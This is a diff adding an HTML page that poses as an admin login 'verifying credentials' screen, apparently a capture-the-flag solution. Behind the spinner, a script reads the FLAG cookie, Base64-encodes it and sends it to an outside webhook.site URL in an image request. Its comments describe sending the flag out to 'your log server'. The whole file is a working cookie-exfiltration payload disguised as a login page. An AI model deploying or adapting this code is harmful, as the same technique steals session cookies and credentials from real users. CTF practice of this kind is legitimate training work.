@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>Admin Login - Verifying...</title>
+    <style>
+        body { font-family: Arial; text-align: center; margin-top: 100px; }
+        .loader { border: 16px solid #f3f3f3; border-top: 16px solid #3498db; border-radius: 50%; width: 120px; height: 120px; animation: spin 2s linear infinite; margin: 0 auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <h1>Admin Panel Access</h1>
+    <p>Verifying credentials...</p>
+    <div class="loader"></div>
+
+    <script>
+        // 等待页面加载完成
+        setTimeout(() => {
+            // 读取 FLAG Cookie
+            const cookies = document.cookie.split(';');
+            let flag = '';
+            for (let c of cookies) {
+                if (c.trim().startsWith('FLAG=')) {
+                    flag = c.split('=')[1];
+                    break;
+                }
+            }
+
+            if (flag) {
+                // 外带 FLAG 到你的日志服务器
+                const payload = btoa(flag); // Base64 避免特殊字符
+                new Image().src = `https://webhook.site/03642dc7-15f6-4593-94a3-11b4c8e939be/flag?c=${payload}&t=${Date.now()}`;
+            }
+        }, 1500);
+    </script>
+</body>
+</html>
